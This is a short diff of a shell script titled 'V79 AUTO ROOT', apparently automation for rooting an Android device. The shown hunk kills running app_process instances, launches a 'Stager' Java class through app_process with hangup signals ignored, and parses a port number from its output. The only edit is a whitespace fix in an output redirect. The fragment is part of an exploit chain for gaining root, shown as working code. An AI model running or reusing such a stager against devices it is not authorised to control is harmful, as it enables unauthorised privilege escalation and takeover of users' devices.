@@ -45,7 +45,7 @@ echo "=== V79 AUTO ROOT (mode=$MODE) ==="
 # [1] Stager
 for P in $(ps -A | grep app_process | grep -v grep | awk '{print $2}'); do kill $P 2>/dev/null; done
 rm -f $TMP/_stager_out.txt
-(trap '' HUP; exec app_process -cp $TMP/Stager.jar /system/bin q3.Stager 1800 </dev/null> $TMP/_stager_out.txt 2>&1) &
+(trap '' HUP; exec app_process -cp $TMP/Stager.jar /system/bin q3.Stager 1800 </dev/null > $TMP/_stager_out.txt 2>&1) &
 sleep 2
 PORT=$(cat $TMP/_stager_out.txt | tr -d '\r' | grep "^ENCAPPORT=" | cut -d= -f2)
 if [ -z "$PORT" ]; then echo "FAIL: no port"; exit 1; fi
